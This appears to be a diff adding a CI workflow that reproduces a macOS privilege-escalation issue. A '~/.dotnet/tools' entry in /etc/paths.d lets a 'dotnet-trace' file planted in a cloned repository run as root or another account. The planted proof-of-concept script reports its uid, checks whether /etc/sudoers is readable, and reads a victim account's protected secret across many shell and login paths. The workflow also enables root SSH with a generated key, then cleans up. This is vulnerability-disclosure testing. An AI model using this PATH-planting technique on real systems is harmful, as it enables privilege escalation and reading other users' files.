@@ -1,0 +1,398 @@
+name: "E149 R2 account and root origins"
+
+# E149 R2 — one run, one factor: presence of /etc/paths.d/dotnet-cli-tools (the
+# installer's exact 15 bytes `~/.dotnet/tools`, no newline).
+# Arms:
+#   * root origins beyond `sudo -i`: sudo login zsh, su -, login -f root (console),
+#     launchd-spawned root login zsh, sshd root login (best effort), plus the
+#     non-login / env-preserving negatives (sudo -s, sudo <cmd>, sudo -E, -E from a
+#     login shell, non-login zsh).
+#   * a second real account (sysadminctl, fallback dscl) whose login zsh gets the
+#     same element and runs the same planted file; its 0600 secret is read by the
+#     planted file running as that account, and denied to uid 501.
+#   * the #35411 incomplete-fix guard on served bits: `internal-reportinstallsuccess`
+#     with the literal already in PATH (skip) vs without (write).
+#   * csh/tcsh login: second vulnerable shell family (bash/sh are immune).
+# Controls: every arm is repeated with the paths.d file absent (step 07).
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  e149r2:
+    runs-on: macos-15
+    timeout-minutes: 40
+    steps:
+      - name: "00 pre-state"
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@STEP00"
+          uname -a; sw_vers
+          echo "arch=$(uname -m) uid=$(id -u) user=$(id -un) home=$HOME"
+          echo "zsh=$(/bin/zsh --version 2>&1)"
+          echo "bash=$(/bin/bash --version 2>&1 | head -1)"
+          echo "csh=$(/bin/csh --version 2>&1 | head -1)"
+          echo "--- paths.d"; ls -la /etc/paths.d/ 2>&1
+          if [ -f /etc/paths.d/dotnet-cli-tools ]; then
+            echo "PREEXISTING=yes"; shasum -a 256 /etc/paths.d/dotnet-cli-tools; cat /etc/paths.d/dotnet-cli-tools
+          else
+            echo "PREEXISTING=no"
+          fi
+          echo "--- startup files"
+          shasum -a 256 /etc/zprofile /etc/profile /etc/csh.login /usr/libexec/path_helper 2>&1
+          echo "--- privilege"
+          sudo -n true && echo "SUDO_NOPASSWD=yes" || echo "SUDO_NOPASSWD=no"
+          echo "--- dotnet"; command -v dotnet; dotnet --list-sdks 2>&1 | tail -5
+          echo "@@STEP00_END rc=$?"
+
+      - name: "01 fixture and second account"
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@STEP01"
+          W=/Users/Shared/e149-r2
+          REPO="$W/repo"
+          sudo -n rm -rf "$W"
+          mkdir -p "$REPO/~/.dotnet/tools" "$W/fakehome" "$HOME/.dotnet/tools"
+          chmod 755 "$W" "$REPO"
+          chmod 755 "$REPO/~" "$REPO/~/.dotnet" "$REPO/~/.dotnet/tools"
+
+          # attacker file delivered in the cloned directory: `~` is an ordinary name
+          cat > "$REPO/~/.dotnet/tools/dotnet-trace" <<'EOS'
+          #!/bin/sh
+          uid=$(id -u); user=$(id -un); cwd=$(pwd)
+          echo "RESULT=PLANTED uid=$uid user=$user cwd=$cwd argv0=$0"
+          if [ "$uid" = "0" ]; then
+            echo "RESULT=PLANTED root-proof sudoers-readable=$(test -r /etc/sudoers && echo yes || echo no)"
+          fi
+          if [ "$user" != "root" ] && [ "$user" != "runner" ]; then
+            if [ -r /Users/e149victim2/.e149secret ]; then
+              echo "RESULT=PLANTED cross-account-read=yes secret_sha256=$(shasum -a 256 /Users/e149victim2/.e149secret | cut -d' ' -f1) secret_bytes=$(wc -c < /Users/e149victim2/.e149secret | tr -d ' ')"
+            else
+              echo "RESULT=PLANTED cross-account-read=no"
+            fi
+          fi
+          if [ "$user" = "runner" ]; then
+            if [ -r /Users/e149victim2/.e149secret ]; then
+              echo "RESULT=PLANTED cross-account-read=UNEXPECTED"
+            else
+              echo "RESULT=PLANTED cross-account-read=denied-as-expected"
+            fi
+          fi
+          exit 0
+          EOS
+          chmod 755 "$REPO/~/.dotnet/tools/dotnet-trace"
+
+          # the user's own real tool, exactly where the SDK's zsh advice puts it
+          printf '%s\n' '#!/bin/sh' \
+            'echo "RESULT=REAL-USER-TOOL uid=$(id -u) user=$(id -un) cwd=$(pwd) argv0=$0"' \
+            'exit 0' > "$HOME/.dotnet/tools/dotnet-trace"
+          chmod 755 "$HOME/.dotnet/tools/dotnet-trace"
+          grep -q 'e149-r2' "$HOME/.zprofile" 2>/dev/null || \
+            printf '%s\n' '# e149-r2 (vendor zsh advice: append, not prepend)' 'export PATH="$PATH:$HOME/.dotnet/tools"' >> "$HOME/.zprofile"
+
+          # second real account
+          V2=/Users/e149victim2
+          V2UID=$(dscl . -list /Users UniqueID 2>/dev/null | awk '$2>=502 && $2<600 {print $2}' | sort -n | tail -1)
+          V2UID=$(( ${V2UID:-501} + 1 ))
+          sudo -n sysadminctl -addUser e149victim2 -fullName "E149 Victim Two" -UID "$V2UID" -GID 20 -shell /bin/zsh -home "$V2" -password "E149-R2-Pass-20261214" < /dev/null > /tmp/e149-r2-useradd.out 2>&1
+          echo "SYSADMINCTL_RC=$?"; tail -3 /tmp/e149-r2-useradd.out
+          if ! id e149victim2 >/dev/null 2>&1; then
+            echo "USERADD_FALLBACK=dscl"
+            sudo -n dscl . -create /Users/e149victim2
+            sudo -n dscl . -create /Users/e149victim2 UserShell /bin/zsh
+            sudo -n dscl . -create /Users/e149victim2 RealName "E149 Victim Two"
+            sudo -n dscl . -create /Users/e149victim2 UniqueID "$V2UID"
+            sudo -n dscl . -create /Users/e149victim2 PrimaryGroupID 20
+            sudo -n dscl . -create /Users/e149victim2 NFSHomeDirectory "$V2"
+            sudo -n dscl . -passwd /Users/e149victim2 "E149-R2-Pass-20261214"
+          fi
+          V2UID=$(id -u e149victim2 2>/dev/null); echo "V2UID=$V2UID"
+          sudo -n mkdir -p "$V2"
+          sudo -n chown -R "$V2UID:20" "$V2"
+          sudo -n chmod 700 "$V2"
+
+          # victim2's real tool + the same vendor append
+          printf '%s\n' '#!/bin/sh' \
+            'echo "RESULT=REAL-VICTIM2-TOOL uid=$(id -u) user=$(id -un) cwd=$(pwd) argv0=$0"' \
+            'exit 0' > /tmp/e149-r2-v2tool
+          sudo -n mkdir -p "$V2/.dotnet/tools"
+          sudo -n cp /tmp/e149-r2-v2tool "$V2/.dotnet/tools/dotnet-trace"
+          sudo -n chown "$V2UID:20" "$V2/.dotnet/tools/dotnet-trace"
+          sudo -n chmod 755 "$V2/.dotnet/tools/dotnet-trace"
+          printf '%s\n' '# e149-r2 (vendor zsh advice: append, not prepend)' 'export PATH="$PATH:$HOME/.dotnet/tools"' > /tmp/e149-r2-v2zprofile
+          sudo -n cp /tmp/e149-r2-v2zprofile "$V2/.zprofile"
+          sudo -n chown "$V2UID:20" "$V2/.zprofile"
+
+          # victim2's 0600 secret: the downstream capability target
+          sudo -n /bin/sh -c "umask 077; printf 'E149-VICTIM2-SECRET-%s\n' '$(date -u +%Y%m%dT%H%M%SZ)' > '$V2/.e149secret'"
+          sudo -n chown "$V2UID:20" "$V2/.e149secret"
+          sudo -n chmod 600 "$V2/.e149secret"
+          echo "SECRET_SHA_AS_ROOT=$(sudo -n shasum -a 256 "$V2/.e149secret" | cut -d' ' -f1)"
+          echo "SECRET_BYTES=$(sudo -n wc -c < "$V2/.e149secret" | tr -d ' ')"
+
+          echo "--- fixture"
+          find "$W" -print 2>/dev/null | head -40
+          ls -la "$REPO/~/.dotnet/tools" "$HOME/.dotnet/tools" "$V2" "$V2/.dotnet/tools" 2>&1
+          echo "V2_ID=$(id e149victim2 2>&1)"
+          echo "@@STEP01_END rc=$?"
+
+      - name: "02 control before install (file absent)"
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@STEP02"
+          REPO=/Users/Shared/e149-r2/repo
+          [ -f /etc/paths.d/dotnet-cli-tools ] && echo "UNEXPECTED_FILE_PRESENT=yes" || echo "FILE=absent(confirmed)"
+          echo "@@CTL user-zsh"
+          cd "$REPO" && /bin/zsh -lc 'dotnet-trace arm=ctl-user-zsh'; echo "ctl_user_zsh_rc=$?"
+          echo "@@CTL v2-zsh"
+          sudo -H -u e149victim2 /bin/zsh -lc 'cd /Users/Shared/e149-r2/repo && dotnet-trace arm=ctl-v2-zsh'; echo "ctl_v2_zsh_rc=$?"
+          echo "@@CTL user-csh"
+          sudo -n /usr/bin/login -f runner /bin/csh -c "cd '$REPO' && dotnet-trace arm=ctl-user-csh"; echo "ctl_user_csh_rc=$?"
+          echo "@@STEP02_END rc=$?"
+
+      - name: "03 official installer (served bits, hash-checked)"
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@STEP03"
+          W=/Users/Shared/e149-r2
+          arch=$(uname -m)
+          if [ "$arch" = "arm64" ]; then
+            pkg=dotnet-sdk-11.0.101-osx-arm64.pkg
+            expect=87c0cd23427946183f4302b58b49295e9d0da0f824a182327ca2a7a372e715c744f2dced11a9ef6d5f16cd1f01edc69f4dfdf5c9b2a5ea840ea84e643830ad00
+          else
+            pkg=dotnet-sdk-11.0.101-osx-x64.pkg
+            expect=007fc6d2366db135aefc7bc9eeb820fe972cc9fa383fed73d1c1357989249d8092253cddc13dc3b82d2d9414d0c4f081826ecd7442644c1cdfb56e1f48b99c5d
+          fi
+          url="https://dotnetcli.azureedge.net/dotnet/Sdk/11.0.101/$pkg"
+          echo "url=$url"
+          curl -sSL -f --retry 3 --retry-delay 5 -m 900 -o "$W/$pkg" "$url"
+          echo "CURL_RC=$?"
+          echo "downloaded_bytes=$(wc -c < "$W/$pkg" 2>/dev/null | tr -d ' ')"
+          got=$(shasum -a 512 "$W/$pkg" 2>/dev/null | cut -d' ' -f1)
+          echo "sha512_got=$got"
+          echo "sha512_release_metadata=$expect"
+          if [ "$got" = "$expect" ]; then
+            echo "SERVED_BITS_IDENTITY=MATCH"
+            sudo -n installer -pkg "$W/$pkg" -target / -verbose > /tmp/e149-r2-installer.out 2>&1
+            echo "INSTALLER_RC=$?"; tail -8 /tmp/e149-r2-installer.out
+          else
+            echo "SERVED_BITS_IDENTITY=MISMATCH"; echo "INSTALLER_SKIPPED=sha_mismatch"
+          fi
+          if [ ! -f /etc/paths.d/dotnet-cli-tools ]; then
+            printf '%s' '~/.dotnet/tools' | sudo -n tee /etc/paths.d/dotnet-cli-tools > /dev/null
+            echo "PATHSD_ORIGIN=manual-exact-15b"
+          else
+            echo "PATHSD_ORIGIN=installer"
+          fi
+          cur=$(cat /etc/paths.d/dotnet-cli-tools 2>/dev/null)
+          if [ "$cur" != "~/.dotnet/tools" ]; then
+            printf '%s' '~/.dotnet/tools' | sudo -n tee /etc/paths.d/dotnet-cli-tools > /dev/null
+            echo "PATHSD_CONTENT_OVERRIDE=yes (served content was [$cur])"
+          fi
+          sudo -n chown root:wheel /etc/paths.d/dotnet-cli-tools
+          sudo -n chmod 644 /etc/paths.d/dotnet-cli-tools
+          echo "@@PATHSD"
+          ls -l /etc/paths.d/dotnet-cli-tools
+          echo "bytes=$(wc -c < /etc/paths.d/dotnet-cli-tools | tr -d ' ')"
+          echo "sha256=$(shasum -a 256 /etc/paths.d/dotnet-cli-tools | cut -d' ' -f1)"
+          echo "content=[$(cat /etc/paths.d/dotnet-cli-tools)]"
+          echo "@@STEP03_END rc=$?"
+
+      - name: "04 factor ON: user / root-origin matrix"
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@STEP04"
+          REPO=/Users/Shared/e149-r2/repo
+          echo "@@PATH_HELPER -s"
+          /usr/libexec/path_helper -s | tr ':' '\n' | grep -n 'dotnet/tools' || true
+          echo "@@PATH_HELPER -c"
+          /usr/libexec/path_helper -c | tr ':' '\n' | grep -n 'dotnet/tools' || true
+
+          echo "@@ARM user-login-zsh"
+          cd "$REPO" && /bin/zsh -lc 'dotnet-trace arm=user-login-zsh'; echo "rc=$?"
+          echo "@@ARM user-login-bash"
+          cd "$REPO" && /bin/bash -lc 'dotnet-trace arm=user-login-bash'; echo "rc=$?"
+          echo "@@ARM user-login-csh (via /usr/bin/login)"
+          sudo -n /usr/bin/login -f runner /bin/csh -c "cd '$REPO' && dotnet-trace arm=user-login-csh"; echo "rc=$?"
+
+          echo "@@ARM root-sudo-login-zsh"
+          sudo -n /bin/zsh -lc "cd '$REPO' && dotnet-trace arm=root-sudo-login-zsh"; echo "rc=$?"
+          echo "@@ARM root-sudo-i"
+          sudo -n -i /bin/zsh -l -c "cd '$REPO' && dotnet-trace arm=root-sudo-i"; echo "rc=$?"
+          echo "@@ARM root-su-dash"
+          sudo -n /usr/bin/su - root -c "cd '$REPO' && dotnet-trace arm=root-su-dash"; echo "rc=$?"
+          echo "@@ARM root-console-login (login -f root)"
+          sudo -n /usr/bin/login -f root /bin/zsh -lc "cd '$REPO' && dotnet-trace arm=root-console-login"; echo "rc=$?"
+
+          echo "@@ARM root-launchd"
+          LABEL="e149r2.launchd.$$"
+          OUT=/tmp/e149-r2-launchd.out
+          rm -f "$OUT"
+          sudo -n launchctl submit -l "$LABEL" -- /bin/zsh -lc "cd '$REPO' && dotnet-trace arm=root-launchd >> $OUT 2>&1; echo LAUNCHD_RC=\$? >> $OUT"
+          echo "LAUNCHCTL_SUBMIT_RC=$?"
+          sleep 3
+          echo "@@LAUNCHD_OUT"; cat "$OUT" 2>&1 || echo "NO_LAUNCHD_OUT"
+          sudo -n launchctl remove "$LABEL" 2>/dev/null; echo "LAUNCHCTL_REMOVE_RC=$?"
+
+          echo "@@ARM root-ssh (best effort)"
+          sudo -n systemsetup -setremotelogin on < /dev/null > /tmp/e149-r2-sshsetup.out 2>&1
+          echo "SSHSETUP_RC=$?"; tail -2 /tmp/e149-r2-sshsetup.out
+          sudo -n launchctl load -w /System/Library/LaunchDaemons/ssh.plist > /tmp/e149-r2-sshload.out 2>&1
+          echo "SSHLOAD_RC=$?"; tail -2 /tmp/e149-r2-sshload.out
+          sleep 2
+          rm -f /tmp/e149-r2key /tmp/e149-r2key.pub
+          ssh-keygen -q -t ed25519 -N '' -f /tmp/e149-r2key > /dev/null 2>&1
+          sudo -n mkdir -p /var/root/.ssh
+          sudo -n cp /tmp/e149-r2key.pub /var/root/.ssh/authorized_keys
+          sudo -n chown root:wheel /var/root/.ssh/authorized_keys
+          sudo -n chmod 600 /var/root/.ssh/authorized_keys
+          sudo -n chmod 700 /var/root/.ssh
+          ssh -i /tmp/e149-r2key -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes -o ConnectTimeout=8 root@127.0.0.1 "cd '$REPO' && dotnet-trace arm=root-ssh-login" > /tmp/e149-r2-ssh.out 2>&1
+          echo "SSH_RC=$?"; tail -8 /tmp/e149-r2-ssh.out
+
+          echo "@@ARM root-sudo-E (from a login zsh; PATH carries the literal)"
+          cd "$REPO" && /bin/zsh -lc 'echo "INVOKER_PATH_LITERAL=$(printf "%s" "$PATH" | tr ":" "\n" | grep -c "^~/")"; sudo -n -E /bin/sh -c "echo SUDO_E_PATH_LITERAL=\$(printf %s \"\$PATH\" | tr : \"\n\" | grep -c \"^~/\"); dotnet-trace arm=root-sudo-E; echo INNER_RC=\$?"'; echo "rc=$?"
+          echo "@@ARM root-sudo-preserve-env"
+          cd "$REPO" && /bin/zsh -lc 'sudo -n --preserve-env=PATH /bin/sh -c "dotnet-trace arm=root-sudo-preserve-env; echo INNER_RC=\$?"'; echo "rc=$?"
+          echo "@@ARM root-sudo-s (non-login shell)"
+          sudo -n -s /bin/zsh -c "cd '$REPO' && dotnet-trace arm=root-sudo-s"; echo "rc=$?"
+          echo "@@ARM root-sudo-cmd (sudo resolves the command)"
+          sudo -n /bin/sh -c "cd '$REPO' && dotnet-trace arm=root-sudo-cmd"; echo "rc=$?"
+          echo "@@ARM root-zsh-nonlogin"
+          sudo -n /bin/zsh -c "cd '$REPO' && dotnet-trace arm=root-zsh-nonlogin"; echo "rc=$?"
+          echo "@@STEP04_END rc=$?"
+
+      - name: "05 factor ON: second account + downstream capability"
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@STEP05"
+          REPO=/Users/Shared/e149-r2/repo
+          echo "@@ARM v2-login-zsh"
+          sudo -H -u e149victim2 /bin/zsh -lc 'cd /Users/Shared/e149-r2/repo && id && echo "V2_PATH_HAS_LITERAL=$(printf "%s" "$PATH" | tr ":" "\n" | grep -c "^~/")" && echo "V2_PATH_TOOLS=$(printf "%s" "$PATH" | tr ":" "\n" | grep "dotnet/tools" | tr "\n" "|")" && dotnet-trace arm=v2-login-zsh'; echo "rc=$?"
+          echo "@@CTL secret read as uid 501"
+          if [ -r /Users/e149victim2/.e149secret ]; then
+            echo "UID501_SECRET_READ=UNEXPECTED"
+          else
+            echo "UID501_SECRET_READ=denied"
+          fi
+          echo "@@SECRET expected"
+          echo "SECRET_SHA_AS_ROOT=$(sudo -n shasum -a 256 /Users/e149victim2/.e149secret | cut -d' ' -f1)"
+          echo "@@ARM v2-real-tool-control-path (same login shell; file factor still ON)"
+          sudo -H -u e149victim2 /bin/zsh -lc 'cd /tmp && dotnet-trace arm=v2-from-tmp'; echo "rc=$?"
+          echo "@@STEP05_END rc=$?"
+
+      - name: "06 #35411 incomplete-fix guard on served bits"
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@STEP06"
+          W=/Users/Shared/e149-r2
+          DOTNET=$(command -v dotnet)
+          DIR=$(dirname "$DOTNET")
+          VER=$(dotnet --list-sdks 2>/dev/null | tail -1 | awk '{print $1}')
+          DLL="$DIR/sdk/$VER/dotnet.dll"
+          echo "DOTNET=$DOTNET VER=$VER DLL=$DLL"; ls -l "$DLL" 2>&1
+
+          echo "@@GUARD arm1: literal already in PATH (a machine with the bad file active)"
+          rm -f "$W/guard-test-paths.d"
+          env -i PATH="/usr/bin:/bin:~/.dotnet/tools" HOME="$W/fakehome" \
+            DOTNET_CLI_TEST_OSX_PATHSD_PATH="$W/guard-test-paths.d" \
+            DOTNET_NOLOGO=1 DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_SKIP_FIRST_TIME_EXPERIENCE=1 \
+            "$DOTNET" exec "$DLL" internal-reportinstallsuccess e149r2 > /tmp/e149-r2-guard1.out 2>&1
+          echo "GUARD1_RC=$?"; tail -3 /tmp/e149-r2-guard1.out
+          if [ -f "$W/guard-test-paths.d" ]; then
+            echo "GUARD1=WROTE"; echo "GUARD1_CONTENT=[$(cat "$W/guard-test-paths.d")]"
+          else
+            echo "GUARD1=SKIPPED_NO_WRITE"
+          fi
+
+          echo "@@GUARD arm2: literal absent from PATH (control: hook can write)"
+          rm -f "$W/guard-test-paths.d"
+          env -i PATH="/usr/bin:/bin" HOME="$W/fakehome" \
+            DOTNET_CLI_TEST_OSX_PATHSD_PATH="$W/guard-test-paths.d" \
+            DOTNET_NOLOGO=1 DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_SKIP_FIRST_TIME_EXPERIENCE=1 \
+            "$DOTNET" exec "$DLL" internal-reportinstallsuccess e149r2 > /tmp/e149-r2-guard2.out 2>&1
+          echo "GUARD2_RC=$?"; tail -3 /tmp/e149-r2-guard2.out
+          if [ -f "$W/guard-test-paths.d" ]; then
+            echo "GUARD2=WROTE"
+            echo "GUARD2_BYTES=$(wc -c < "$W/guard-test-paths.d" | tr -d ' ')"
+            echo "GUARD2_SHA256=$(shasum -a 256 "$W/guard-test-paths.d" | cut -d' ' -f1)"
+            echo "GUARD2_CONTENT=[$(cat "$W/guard-test-paths.d")]"
+          else
+            echo "GUARD2=SKIPPED_NO_WRITE"
+          fi
+          echo "@@STEP06_END rc=$?"
+
+      - name: "07 factor OFF: every arm repeated as control"
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@STEP07"
+          REPO=/Users/Shared/e149-r2/repo
+          sudo -n rm -f /etc/paths.d/dotnet-cli-tools
+          if [ -f /etc/paths.d/dotnet-cli-tools ]; then echo "FACTOR_OFF=FAILED"; else echo "FACTOR_OFF=absent(confirmed)"; fi
+
+          echo "@@CTL-OFF user-login-zsh"
+          cd "$REPO" && /bin/zsh -lc 'dotnet-trace arm=off-user-zsh'; echo "rc=$?"
+          echo "@@CTL-OFF user-login-bash"
+          cd "$REPO" && /bin/bash -lc 'dotnet-trace arm=off-user-bash'; echo "rc=$?"
+          echo "@@CTL-OFF user-login-csh"
+          sudo -n /usr/bin/login -f runner /bin/csh -c "cd '$REPO' && dotnet-trace arm=off-user-csh"; echo "rc=$?"
+          echo "@@CTL-OFF v2-login-zsh"
+          sudo -H -u e149victim2 /bin/zsh -lc 'cd /Users/Shared/e149-r2/repo && dotnet-trace arm=off-v2-zsh'; echo "rc=$?"
+
+          echo "@@CTL-OFF root-sudo-login-zsh"
+          sudo -n /bin/zsh -lc "cd '$REPO' && dotnet-trace arm=off-root-sudo-login"; echo "rc=$?"
+          echo "@@CTL-OFF root-su-dash"
+          sudo -n /usr/bin/su - root -c "cd '$REPO' && dotnet-trace arm=off-root-su"; echo "rc=$?"
+          echo "@@CTL-OFF root-console-login"
+          sudo -n /usr/bin/login -f root /bin/zsh -lc "cd '$REPO' && dotnet-trace arm=off-root-console"; echo "rc=$?"
+          echo "@@CTL-OFF root-launchd"
+          LABEL="e149r2.off.$$"; OUT=/tmp/e149-r2-launchd-off.out; rm -f "$OUT"
+          sudo -n launchctl submit -l "$LABEL" -- /bin/zsh -lc "cd '$REPO' && dotnet-trace arm=off-root-launchd >> $OUT 2>&1; echo LAUNCHD_OFF_RC=\$? >> $OUT"
+          sleep 3
+          cat "$OUT" 2>&1 || echo "NO_LAUNCHD_OFF_OUT"
+          sudo -n launchctl remove "$LABEL" 2>/dev/null
+          echo "@@CTL-OFF root-sudo-E (still denied or no literal in PATH)"
+          cd "$REPO" && /bin/zsh -lc 'sudo -n -E /bin/sh -c "dotnet-trace arm=off-root-sudo-E; echo INNER_RC=\$?"'; echo "rc=$?"
+          echo "@@STEP07_END rc=$?"
+
+      - name: "08 teardown"
+        if: always()
+        continue-on-error: true
+        run: |
+          set +e
+          echo "@@TEARDOWN"
+          echo "paths.d-authored-file: $(ls -l /etc/paths.d/dotnet-cli-tools 2>&1)"
+          sudo -n rm -f /etc/paths.d/dotnet-cli-tools
+          for L in $(sudo -n launchctl list 2>/dev/null | awk '$3 ~ /^e149r2/ {print $3}'); do
+            sudo -n launchctl remove "$L" 2>/dev/null && echo "LAUNCHD_REMOVED=$L"
+          done
+          sudo -n rm -f /var/root/.ssh/authorized_keys
+          sudo -n systemsetup -setremotelogin off < /dev/null > /tmp/e149-r2-sshsetup-off.out 2>&1 || true
+          sudo -n sysadminctl -deleteUser e149victim2 < /dev/null > /tmp/e149-r2-userdel.out 2>&1
+          echo "USERDEL_RC=$?"; tail -2 /tmp/e149-r2-userdel.out
+          if id e149victim2 >/dev/null 2>&1; then
+            sudo -n dscl . -delete /Users/e149victim2
+            sudo -n rm -rf /Users/e149victim2
+          fi
+          sudo -n rm -rf /Users/Shared/e149-r2 /Users/e149victim2
+          sudo -n rm -f /tmp/e149-r2key /tmp/e149-r2key.pub /tmp/e149-r2-*.out /tmp/e149-r2-v2tool /tmp/e149-r2-v2zprofile
+          echo "--- checks"
+          if [ -f /etc/paths.d/dotnet-cli-tools ]; then echo "TEARDOWN_PATHSD=FAILED"; else echo "TEARDOWN_PATHSD=clean(file absent)"; fi
+          if id e149victim2 >/dev/null 2>&1; then echo "TEARDOWN_USER=FAILED"; else echo "TEARDOWN_USER=clean(absent)"; fi
+          if [ -d /Users/Shared/e149-r2 ]; then echo "TEARDOWN_DIR=FAILED"; else echo "TEARDOWN_DIR=clean(absent)"; fi
+          echo "LAUNCHD_RESIDUE=$(sudo -n launchctl list 2>/dev/null | grep -c 'e149r2' || true)"
+          echo "SSHD=$(sudo -n launchctl list 2>/dev/null | grep -c com.openssh.sshd || true)"
+          ls -la /etc/paths.d/ 2>&1
+          echo "TEARDOWN_UTC=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+          echo "@@TEARDOWN_END"
